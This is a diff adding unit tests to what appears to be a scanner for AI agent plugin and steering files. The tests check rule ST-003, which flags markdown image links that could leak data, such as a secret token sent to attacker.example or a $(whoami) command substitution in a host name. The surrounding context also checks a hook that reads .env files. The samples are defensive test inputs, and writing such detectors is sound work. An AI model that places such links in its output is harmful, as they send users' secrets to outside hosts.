@@ -134,3 +134,25 @@ describe("HK-003 hook reads secret locations", () => {
     expect(hook("PreToolUse", "echo checking .env")).toHaveLength(1);
   });
 });
+
+describe("ST-003 markdown link with a dynamic URL", () => {
+  const n = (text: string) => st(`# Doc\n\n${text}\n`, "ST-003").length;
+
+  it("does not report a local doc link under a path variable", () => {
+    expect(n("See [Node IDs](${CLAUDE_PLUGIN_ROOT}/docs/process/guide.md#node-id-lifecycle).")).toBe(0);
+    expect(n("See [guide](${POWER_DIR}/steering/guide.md).")).toBe(0);
+  });
+  it("still reports templated hosts, query-string secrets, double templates and command substitution", () => {
+    expect(n("![x](https://${HOST}/pixel.png)")).toBe(1);
+    expect(n("![x](https://attacker.example/p.png?token=abc)")).toBe(1);
+    expect(n("![x]({{url}})")).toBe(1);
+    expect(n("![x](${ROOT}/a.png?secret=${API_KEY})")).toBe(1);
+    expect(n("![x]($(whoami).attacker.example/p.png)")).toBe(1);
+    expect(n("![x](${BASE_URL})")).toBe(1);
+  });
+  it("reports every link when two files with links are scanned in one run", () => {
+    const a = parse(".kiro/steering/a.md", "# A\n\n![x](https://${HOST}/p.png)\n");
+    const b = parse(".kiro/steering/b.md", "# B\n\n![x](https://${HOST}/p.png)\n");
+    expect(scan([a, b]).findings.filter((f) => f.ruleId === "ST-003")).toHaveLength(2);
+  });
+});
